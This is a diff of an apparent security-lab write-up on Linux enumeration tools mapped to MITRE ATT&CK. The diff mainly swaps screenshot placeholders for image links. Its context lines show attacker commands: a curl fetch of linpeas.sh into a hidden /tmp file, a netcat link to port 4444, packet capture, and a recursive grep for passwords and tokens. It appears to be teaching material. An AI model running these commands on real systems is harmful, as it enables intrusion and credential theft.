@@ -629,7 +629,6 @@ curl -s http://192.168.3.x/linpeas.sh -o /tmp/.le && chmod +x /tmp/.le
 
 **Reference:** GTFOBins / man page | **MITRE ATT&CK:** T1105 (Ingress Tool Transfer)
 
-*(paste screenshot of your output here)*
 
 ### A2. nc (netcat)
 
@@ -650,7 +649,6 @@ nc -nv 192.168.3.x 4444
 
 **Reference:** GTFOBins / man page | **MITRE ATT&CK:** T1095 (Non-Application Layer Protocol)
 
-*(paste screenshot of your output here)*
 
 ### A3. tcpdump
 
@@ -672,7 +670,6 @@ sudo tcpdump -i any -c 100 -w /tmp/cap.pcap
 
 **Reference:** man page / MITRE | **MITRE ATT&CK:** T1040 (Network Sniffing)
 
-*(paste screenshot of your output here)*
 
 ### A4. grep (recursive credential hunt)
 
@@ -695,8 +692,6 @@ grep -rniI "password\|passwd\|secret\|api_key\|token" /etc /home /var/www 2>/dev
 
 **Reference:** GTFOBins / man page | **MITRE ATT&CK:** T1552.001 (Unsecured Credentials: Credentials In Files)
 
-*(paste screenshot of your output here)*
-
 ### A5. strings
 
 **Command and flags:**
@@ -714,8 +709,6 @@ strings -n 8 /path/to/binary_or_dump
 **Why an attacker wants it:** Secrets and useful metadata often hide inside binaries and dumps that aren't greppable as plain text. `strings` pulls them out with a preinstalled coreutils binary, no special tooling needed.
 
 **Reference:** man page / MITRE | **MITRE ATT&CK:** T1005 (Data from Local System)
-
-*(paste screenshot of your output here)*
 
 ---
 
@@ -848,7 +841,7 @@ ls -1 /tmp/enumeration | wc -l   # expect 32
 find /tmp/enumeration -type f -empty   # expect no output (no empty files)
 ```
 
-*(screenshot: script run - 32 files regenerated, none empty)*
+<img width="577" height="303" alt="image" src="https://github.com/user-attachments/assets/d608b834-8abf-4df0-9c5b-01f07a3cd9b5" />
 
 ---
 
@@ -862,7 +855,7 @@ Compress all output files into one archive with each tool, and verify extraction
 tar -czvf enumeration.tar.gz -C /tmp enumeration
 ```
 
-*(paste screenshot of tar creating the archive)*
+<img width="625" height="641" alt="image" src="https://github.com/user-attachments/assets/1da1fe18-4f43-4a68-8c58-a562d5753d33" />
 
 ### Archive with zip
 
@@ -870,7 +863,7 @@ tar -czvf enumeration.tar.gz -C /tmp enumeration
 zip -r enumeration.zip /tmp/enumeration
 ```
 
-*(paste screenshot of zip creating the archive)*
+<img width="596" height="664" alt="image" src="https://github.com/user-attachments/assets/95fa99c0-bcae-47a2-ae71-05113a6e2721" />
 
 ### Verify the archives
 
@@ -880,9 +873,7 @@ mkdir -p /tmp/extract_test && tar -xzvf enumeration.tar.gz -C /tmp/extract_test
 diff -r /tmp/enumeration /tmp/extract_test/enumeration && echo "archive verified"
 ```
 
-*(paste screenshot of archive listing and successful extraction)*
-
-*(Optional 7z: `7z a enumeration.7z /tmp/enumeration` — include a screenshot if you use it.)*
+<img width="641" height="598" alt="image" src="https://github.com/user-attachments/assets/c7ba4070-af9d-468f-91aa-80d282dda8e2" />
 
 **Archive link:** *(link to `enumeration.tar.gz` / `enumeration.zip` in the repo)*
 
